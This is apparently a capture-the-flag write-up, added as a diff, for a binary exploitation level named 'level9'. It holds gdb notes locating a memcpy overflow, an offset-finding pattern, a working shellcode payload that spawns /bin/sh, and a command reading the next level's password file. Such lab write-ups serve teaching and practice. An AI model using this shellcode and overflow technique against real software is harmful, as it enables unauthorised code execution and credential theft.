@@ -1,0 +1,30 @@
+spawn shell code
+*the goal is to inject and execute arbitrary code
+
+info functions
+disas 0x080485f4
+
+*It requires at least one command line argument, or it will just exit.
+*creates the first N object with an integer argument = 5.
+*then creates the second N object with value 6
+
+disas 0x0804864b
+
+*User input is passed to obj1->setAnnotation(argv[1])
+*uses memcpy to copy user controlled data to memory (overflow target)
+
+check how many bytes are needed to overwrite the buffer
+r 'AAA%AAsAABAA$AAnAACAA-AA(AADAA;AA)AAEAAaAA0AAFAAbAA1AAGAAcAA2AAHAAdAA3AAIAAeAA4AAJAAfAA5AAKAAgAA6AALAAhAA7AAMAAiAA8AANAAjAA9AAOAAkAAPAAlAAQAAmAARAAoAASAApAATAAqAAUAArAAVAAtAAWAAuAAXAAvAAYAAwAAZAAxAAyA'
+b *0x8048677
+r $(python -c "print 'B'*108")
+x $esp
+ni
+x/100xg 0x0804a008
+
+*program is tries to dereference the 4 bytes after the offset 2 times
+r $(python -c "print 'A'* 108 + BBBB'")
+
+payload
+
+./level9 $(python -c "print '\x10\xa0\x04\x08' + '\x31\xc9\xf7\xe1\x51\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\xb0\x0b\xcd\x80' + 'A' * 83 + '\x0c\xa0\x04\x08'")
+ cat /home/user/bonus0/.pass
